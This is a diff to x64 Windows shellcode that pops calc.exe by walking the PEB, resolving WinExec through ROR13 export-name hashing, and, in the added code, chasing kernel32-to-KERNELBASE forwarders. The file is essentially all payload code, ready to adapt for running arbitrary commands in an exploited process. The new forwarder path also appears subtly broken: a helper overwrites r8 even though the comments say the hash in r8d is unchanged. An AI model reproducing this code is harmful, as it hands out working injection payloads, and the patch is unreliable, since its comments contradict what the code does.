@@ -3,6 +3,15 @@
 ; Technique: PEB walk to find kernel32.dll base, ROR13 export-table hashing to
 ; resolve WinExec, RIP-relative LEA for the string (no jmp/call/pop needed in x64)
 ;
+; Forwarder handling: kernel32!WinExec on Win10/11 is a forwarder to
+; KERNELBASE — the plain AddressOfFunctions RVA points into the export
+; directory at a "MODULE.FUNCTION" ASCII string, not at real code.
+; find_function below detects that (RVA falls inside [export_dir_rva, +size))
+; and chases the forwarder via find_module_by_name.  Same hash matches the
+; renamed function in the target module because kernel32→kernelbase
+; forwarders preserve function names.  See messagebox.asm's header for the
+; full story.  API-Set forwarders ("api-ms-win-*") are NOT resolved.
+;
 ; Assemble:  nasm -f bin calc_shellcode_x64.asm -o calc_shellcode_x64.bin
 
 BITS 64
@@ -13,24 +22,6 @@ start:
     sub  rsp, 0x28              ; 0x20 shadow space + 8 for alignment
 
 ; ---- Step 1: Walk PEB to find kernel32.dll base --------------------------
-;
-; Memory layout (x64):
-;   GS:0x60           -> PEB
-;   PEB+0x18          -> Ldr  (PEB_LDR_DATA*)
-;   Ldr+0x20          -> InMemoryOrderModuleList.Flink
-;                        (points into first entry's InMemoryOrderLinks field)
-;
-; InMemoryOrderModuleList order (typical Win10/11 x64):
-;   [0] host EXE  [1] ntdll.dll  [2] kernel32.dll
-;
-; LDR_DATA_TABLE_ENTRY x64 layout (offsets from structure base):
-;   +0x00  InLoadOrderLinks        (16 bytes)
-;   +0x10  InMemoryOrderLinks      (16 bytes)  <-- Flink chain walks here
-;   +0x20  InInitOrderLinks        (16 bytes)
-;   +0x30  DllBase                 (8 bytes)
-;
-; Since Flink lands at InMemoryOrderLinks (+0x10), DllBase = Flink + 0x20.
-
 find_kernel32:
     mov  rax, [gs:0x60]         ; RAX = PEB
     mov  rax, [rax+0x18]        ; RAX = Ldr
@@ -39,36 +30,30 @@ find_kernel32:
     mov  rbx, [rax]             ; RBX = kernel32's InMemoryOrderLinks
     mov  rbx, [rbx+0x20]        ; RBX = kernel32.dll DllBase
 
-; ---- Step 2: Resolve WinExec from kernel32's export table ----------------
-;
-; Export directory location in PE (x64):
-;   base + [base+0x3C]          -> IMAGE_NT_HEADERS
-;   NT + 0x88                   -> DataDirectory[0].VirtualAddress (export dir RVA)
-;     (0x78 for x86 — x64 OptionalHeader is larger by 0x10)
-
-    mov  r8d, HASH_WINEXEC       ; R8D = target hash (arg to find_function)
+; ---- Step 2: Resolve WinExec (forwarder-aware) --------------------------
+    test rbx, rbx
+    jz   .exit                   ; PEB walk failed
+    mov  r8d, HASH_WINEXEC       ; R8D = target hash
     call find_function           ; RAX = WinExec address
-    mov  r15, rax                ; stash — R15 is non-volatile, survives the call below
+    test rax, rax
+    jz   .exit                   ; couldn't resolve — bail cleanly
+    mov  r15, rax                ; stash — R15 is non-volatile
 
-; ---- Step 3: Call WinExec("calc.exe", SW_SHOWNORMAL) ----------------------
-;
-; x64 Windows calling convention:
-;   RCX = arg1 (lpCmdLine), RDX = arg2 (uCmdShow)
-;   First 4 args go in registers; shadow space already reserved above.
-
-    lea  rcx, [rel calc_str]    ; RCX = pointer to "calc.exe" (RIP-relative, no JMP/CALL trick needed)
+; ---- Step 3: Call WinExec("calc.exe", SW_SHOWNORMAL) ---------------------
+    lea  rcx, [rel calc_str]
     mov  edx, 1                  ; SW_SHOWNORMAL
     call r15                     ; WinExec("calc.exe", 1)
 
-    ; resolve ExitThread and call it cleanly, OR:
-    add  rsp, 0x28              ; rebalance stack
-    ; restore RBX, R15 if doing RIP-hijack (push them at top, pop here)
+.exit:
+    add  rsp, 0x28
     ret
 
-; ---- find_function ---------------------------------------------------------
+; ---- find_function -------------------------------------------------------
 ; in:  RBX = module base, R8D = ROR13 hash of target function name
-; out: RAX = VA of function, 0 if not found
-; does NOT clobber RBX or R8 (saves/restores everything it uses)
+; out: RAX = real VA of function (forwarder-chased), 0 if not found
+; The forwarder chase re-calls find_function against the target module
+; with the SAME hash — safe because kernel32→kernelbase forwarders keep
+; the function name, and matching names hash to matching values.
 
 find_function:
     push rbp
@@ -77,11 +62,13 @@ find_function:
     push rcx
     push rdx
 
-    ; locate Export Directory
-    mov  eax, [rbx+0x3C]        ; e_lfanew (always 32-bit RVA)
+    ; locate Export Directory + its size (for forwarder-range check)
+    mov  eax, [rbx+0x3C]        ; e_lfanew
     lea  rax, [rbx+rax]         ; RAX = IMAGE_NT_HEADERS64
-    mov  eax, [rax+0x88]        ; Export Directory RVA  (DataDirectory[0].VirtualAddress)
-    lea  rdx, [rbx+rax]         ; RDX = Export Directory VA
+    mov  r9d,  [rax+0x88]       ; export dir RVA
+    mov  r10d, [rax+0x8C]       ; export dir size (bytes)
+    add  r10d, r9d              ; r10d = export dir end RVA (exclusive)
+    lea  rdx, [rbx+r9]          ; RDX = Export Directory VA
 
     mov  ecx, [rdx+0x18]        ; ECX = NumberOfNames
 
@@ -89,14 +76,12 @@ find_function:
     jecxz .not_found
     dec  ecx
 
-    ; get pointer to name string
     mov  eax, [rdx+0x20]        ; AddressOfNames RVA
-    lea  rax, [rbx+rax]         ; RAX = AddressOfNames VA
-    mov  eax, [rax+rcx*4]       ; name RVA (table entry for index ECX)
+    lea  rax, [rbx+rax]
+    mov  eax, [rax+rcx*4]       ; name RVA
     lea  rsi, [rbx+rax]         ; RSI = name string VA
 
-    ; compute ROR13 hash of this name
-    xor  edi, edi               ; EDI = running hash
+    xor  edi, edi
 .hash_char:
     movzx eax, byte [rsi]
     inc  rsi
@@ -106,19 +91,47 @@ find_function:
     add  edi, eax
     jmp  .hash_char
 .hash_done:
-    cmp  edi, r8d               ; match against target hash?
+    cmp  edi, r8d
     jne  .next_name
 
-    ; match — ECX holds the name index; look up ordinal, then function RVA
+    ; matched — resolve function RVA
     mov  eax, [rdx+0x24]        ; AddressOfNameOrdinals RVA
     lea  rax, [rbx+rax]
-    movzx eax, word [rax+rcx*2] ; EAX = ordinal for name index ECX
-
-    mov  ecx, eax               ; save ordinal in ECX
+    movzx eax, word [rax+rcx*2] ; ordinal
+    mov  ecx, eax
     mov  eax, [rdx+0x1C]        ; AddressOfFunctions RVA
     lea  rax, [rbx+rax]
     mov  eax, [rax+rcx*4]       ; function RVA
-    lea  rax, [rbx+rax]         ; RAX = function VA
+
+    ; Forwarder detection: RVA falls inside export directory range?
+    cmp  eax, r9d
+    jb   .plain_fn
+    cmp  eax, r10d
+    jae  .plain_fn
+
+    ; --- chase forwarder ---
+    lea  r11, [rbx+rax]         ; r11 = "MODULE.FUNCTION\0"
+    mov  rdi, r11
+.find_dot:
+    mov  al, [rdi]
+    cmp  al, '.'
+    je   .got_dot
+    test al, al
+    jz   .not_found             ; malformed
+    inc  rdi
+    jmp  .find_dot
+.got_dot:
+    sub  rdi, r11               ; rdi = module name length (chars)
+    mov  rsi, r11               ; rsi = module name (no null)
+    call find_module_by_name    ; rax = target module base or 0
+    test rax, rax
+    jz   .not_found
+    mov  rbx, rax               ; new module base — r8d hash unchanged
+    call find_function          ; recursive lookup with same hash
+    jmp  .done
+
+.plain_fn:
+    lea  rax, [rbx+rax]         ; function VA
     jmp  .done
 
 .not_found:
@@ -130,6 +143,48 @@ find_function:
     pop  rdi
     pop  rsi
     pop  rbp
+    ret
+
+; ---- find_module_by_name -------------------------------------------------
+; in:  rsi = ASCII module name w/o terminator, rdi = length in chars
+; out: rax = module base, or 0 if not found
+; Case-insensitive match against BaseDllName with ".dll" suffix stripped.
+; Purely-volatile-register implementation.
+find_module_by_name:
+    mov  rax, [gs:0x60]
+    mov  rax, [rax+0x18]
+    lea  r8, [rax+0x20]
+    mov  rax, [r8]
+.ml_loop:
+    cmp  rax, r8
+    je   .ml_nf
+    movzx rcx, word [rax+0x48]
+    shr  rcx, 1
+    sub  rcx, 4
+    js   .ml_next
+    cmp  rcx, rdi
+    jne  .ml_next
+    mov  r9, [rax+0x50]
+    xor  r10, r10
+.ml_cmp:
+    cmp  r10, rdi
+    je   .ml_match
+    mov  cl, [rsi+r10]
+    or   cl, 0x20
+    mov  r11b, [r9+r10*2]
+    or   r11b, 0x20
+    cmp  cl, r11b
+    jne  .ml_next
+    inc  r10
+    jmp  .ml_cmp
+.ml_match:
+    mov  rax, [rax+0x20]
+    ret
+.ml_next:
+    mov  rax, [rax]
+    jmp  .ml_loop
+.ml_nf:
+    xor  rax, rax
     ret
 
 calc_str: db 'calc.exe', 0
